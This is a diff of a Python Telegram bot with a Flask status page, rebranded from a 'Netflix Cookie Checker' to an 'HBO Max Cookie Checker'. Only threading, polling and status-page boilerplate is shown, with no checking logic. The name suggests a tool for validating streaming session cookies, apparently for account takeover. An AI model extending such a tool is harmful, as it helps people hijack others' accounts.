-    """Run bot in a separate thread with signal handling disabled"""
     global application
 
     logger.info("=" * 60)
-    logger.info("🤖 NETFLIX COOKIE CHECKER BOT")
+    logger.info("🤖 HBO MAX COOKIE CHECKER BOT")
     logger.info("=" * 60)
 
     if not BOT_TOKEN:
@@ -816,14 +732,12 @@ def run_bot_in_thread():
         return
 
     try:
-        # Create a new event loop for this thread
         loop = asyncio.new_event_loop()
         asyncio.set_event_loop(loop)
 
         logger.info("✅ Event loop created")
         logger.info("🏗️ Building application...")
 
-        # Build application
         application = ApplicationBuilder().token(BOT_TOKEN).build()
 
         logger.info("✅ Application built successfully")
@@ -837,11 +751,10 @@ def run_bot_in_thread():
         logger.info("✅ Handlers registered")
         logger.info("🚀 Starting polling...\n")
 
-        # Run polling WITHOUT signal handlers (they don't work in threads)
         loop.run_until_complete(
             application.run_polling(
                 allowed_updates=Update.ALL_TYPES,
-                stop_signals=()  # Disable signal handling in thread
+                stop_signals=()
             )
         )
 
@@ -852,14 +765,13 @@ def run_bot_in_thread():
         logger.info("🛑 Bot stopped")
 
 
-# Flask Routes
 @app_flask.route("/", methods=["GET"])
 def index():
     bot_status = "🟢 Running" if application else "🔴 Stopped"
     return f"""
     <html>
         <head>
-            <title>Netflix Cookie Checker Bot</title>
+            <title>HBO Max Cookie Checker Bot</title>
             <style>
                 body {{ font-family: Arial; margin: 40px; background-color: #f5f5f5; }}
                 .container {{ background: white; padding: 30px; border-radius: 10px; box-shadow: 0 2px 4px rgba(0,0,0,0.1); }}
@@ -873,11 +785,10 @@ def index():
         </head>
         <body>
             <div class="container">
-                <h1>✅ Netflix Cookie Checker Bot</h1>
+                <h1>✅ HBO Max Cookie Checker Bot</h1>
                 <div class="status {'running' if application else 'stopped'}">
                     <p><b>Bot Status:</b> {bot_status}</p>
                     <p><b>BOT_TOKEN:</b> {'✅ Set' if BOT_TOKEN else '❌ Not Set'}</p>
-                    <p><b>BOT_link: <a href="https://t.me/Cook2linkbot">Redirect</a></b></p>
                     <p><b>Port:</b> {PORT}</p>
                 </div>
                 <hr>
@@ -907,14 +818,11 @@ if __name__ == "__main__":
         logger.error("❌ BOT_TOKEN environment variable is not set!")
         sys.exit(1)
 
-    # Start bot in background thread
     bot_thread = Thread(target=run_bot_in_thread, daemon=False)
     bot_thread.start()
 
-    # Wait for bot to initialize
     time.sleep(5)
 
-    # Run Flask
     logger.info(f"🚀 Starting Flask server on port {PORT}\n")
 
     try:
